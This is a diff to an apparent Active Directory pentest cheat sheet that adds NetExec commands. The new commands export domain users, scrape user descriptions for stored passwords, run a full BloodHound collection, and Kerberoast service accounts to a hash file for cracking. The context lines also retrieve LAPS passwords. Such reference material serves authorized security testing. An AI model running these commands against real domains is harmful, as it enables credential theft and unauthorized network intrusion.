@@ -1075,6 +1075,9 @@ GetLAPSPassword.py "$DOMAIN/$USER:$PASS"@"$DC"
 # Check SMB connectivity and authentication
 nxc smb "$DC" -u "$USER" -p "$PASS"
 
+# Users Export
+nxc smb domain.local -u '$USER' -p '$PASS' --users-export users.txt
+
 # Enumerate SMB shares
 nxc smb "$DC" -u "$USER" -p "$PASS" --shares
 
@@ -1126,6 +1129,14 @@ nxc ldap "$DC" -u "$USER" -p "$PASS" --trusted-for-delegation
 # Enumerate domain functional information
 nxc ldap "$DC" -u "$USER" -p "$PASS" --get-sid
 
+# user description because sometimes, passwords are left as notes
+nxc ldap domain.local -u '$USER' -p '$PASS' --kdcHost dc01.domain.local -M get-desc-users
+
+# BloodHound Collection with nxc
+nxc ldap domain.local -u '$USER' -p '$PASS' --bloodhound -c All --dns-server
+
+# Kerberoasting to crack 
+nxc ldap domain.local -u '$USER' -p '$PASS' --kerberoasting krb.txt   
 
 # -------------------- WinRM --------------------
 
